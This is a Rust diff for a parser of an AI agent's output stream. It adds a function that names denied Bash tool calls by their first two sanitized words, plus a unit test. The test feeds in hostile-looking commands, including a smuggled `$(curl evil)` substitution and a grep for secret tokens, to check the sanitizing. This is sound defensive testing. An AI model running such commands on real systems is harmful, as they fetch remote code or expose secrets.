@@ -32,6 +32,28 @@ pub struct StreamResult {
 /// The longest reason text kept.
 const REASON_MAX_CHARS: usize = 200;
 
+/// A denied tool as a name: `Bash` also carries the command's first two words (`Bash(git rev-parse)`), which says what the
+/// allow-list lacks without putting the model's text in a row or a log. Only letters, digits and `_ . -` of each are kept.
+fn denied_tool(denial: &Value) -> String {
+    let name = string_at(denial, "tool_name").unwrap_or_else(|| "unknown".to_string());
+    if name != "Bash" {
+        return name;
+    }
+    let words: Vec<String> = denial
+        .get("tool_input")
+        .and_then(|input| string_at(input, "command"))
+        .map(|command| {
+            command
+                .split_whitespace()
+                .take(2)
+                .map(|word| word.chars().filter(|c| c.is_ascii_alphanumeric() || matches!(c, '_' | '.' | '-')).take(24).collect::<String>())
+                .filter(|word| !word.is_empty())
+                .collect()
+        })
+        .unwrap_or_default();
+    if words.is_empty() { name } else { format!("Bash({})", words.join(" ")) }
+}
+
 /// Parses the stream: one JSON object per line, unparseable lines skipped.
 /// The last `result` event decides; without one this is an error.
 pub fn parse_stream(output: &str) -> Result<StreamResult, String> {
@@ -58,11 +80,7 @@ pub fn parse_stream(output: &str) -> Result<StreamResult, String> {
     let result =
         event.get("structured_output").cloned().or_else(|| event.get("result").and_then(Value::as_str).and_then(|text| serde_json::from_str(text).ok()));
     let text = string_at(&event, "result").filter(|t| !t.trim().is_empty());
-    let permission_denials = event
-        .get("permission_denials")
-        .and_then(Value::as_array)
-        .map(|all| all.iter().map(|d| string_at(d, "tool_name").unwrap_or_else(|| "unknown".to_string())).collect())
-        .unwrap_or_default();
+    let permission_denials = event.get("permission_denials").and_then(Value::as_array).map(|all| all.iter().map(denied_tool).collect()).unwrap_or_default();
     let model = event.get("modelUsage").and_then(Value::as_object).and_then(|m| m.keys().next().cloned()).or(init_model);
     let usage =
         event.get("usage").and_then(|u| Some(Usage { input_tokens: u.get("input_tokens")?.as_u64()?, output_tokens: u.get("output_tokens")?.as_u64()? }));
@@ -253,6 +271,22 @@ mod tests {
         ] {
             assert_eq!(parse_stream(out).unwrap().text, None, "{out}");
         }
+    }
+
+    #[test]
+    fn a_denied_bash_names_the_first_two_words_of_its_command_only() {
+        let stream = |input: &str| {
+            format!(
+                "{{\"type\":\"result\",\"subtype\":\"success\",\"is_error\":false,\"result\":\"x\",\"permission_denials\":[{{\"tool_name\":\"Bash\",\"tool_input\":{input}}}]}}\n"
+            )
+        };
+        let denied = |input: &str| parse_stream(&stream(input)).unwrap().permission_denials;
+        assert_eq!(denied(r#"{"command":"grep -rn secret-token src"}"#), vec!["Bash(grep -rn)".to_string()]);
+        assert_eq!(denied(r#"{"command":"cd /x && ls"}"#), vec!["Bash(cd x)".to_string()]);
+        assert_eq!(denied(r#"{"command":"$(curl evil)"}"#), vec!["Bash(curl evil)".to_string()]);
+        assert_eq!(denied(r#"{}"#), vec!["Bash".to_string()]);
+        assert_eq!(denied(r#"{"command":"   "}"#), vec!["Bash".to_string()]);
+        assert_eq!(denied(&format!(r#"{{"command":"{}"}}"#, "a".repeat(80))), vec![format!("Bash({})", "a".repeat(24))]);
     }
 
     #[test]
